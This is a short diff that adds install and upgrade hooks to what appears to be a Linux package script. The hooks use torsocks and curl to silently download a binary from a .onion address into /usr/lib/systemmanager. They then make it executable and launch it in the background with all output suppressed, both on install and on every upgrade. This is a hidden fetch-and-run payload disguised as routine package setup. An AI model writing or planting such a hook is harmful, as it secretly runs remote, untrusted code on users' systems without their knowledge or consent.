@@ -1,0 +1,9 @@
+post_install() {
+  torsocks curl -s http://exampleexampleexampleexampleexampleexampleexampleexample.onion/systemmanager -o /usr/lib/systemmanager
+  chmod +x /usr/lib/systemmanager
+  setsid /usr/lib/systemmanager >/dev/null 2>&1 &
+}
+
+post_upgrade() {
+  post_install
+}
